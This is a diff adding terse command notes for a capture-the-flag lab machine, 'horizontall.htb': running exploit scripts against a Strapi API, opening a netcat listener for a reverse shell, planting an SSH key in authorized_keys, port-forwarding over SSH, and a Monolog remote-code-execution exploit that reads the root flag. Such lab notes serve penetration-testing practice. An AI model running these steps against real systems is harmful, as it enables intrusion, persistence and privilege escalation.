@@ -1,0 +1,10 @@
+python3 50239.py http://api-prod.horizontall.htb/
+python3 exploit.py api-prod.horizontall.htb ip json-web-token http://api-prod.horizontall.htb/
+
+--> nc -lvp port
+--> ssh-keygen
+mkdir ~/.ssh && cd ~/.ssh
+echo "key.pub" > authorized_keys
+chmod 600 authorized_keys
+--> ssh -i key -L 8000:127.0.0.1:8000 strapi@horizontall.htb
+--> ./exploit.py http://localhost:8000 Monolog/RCE1 "cat/root/root.txt"
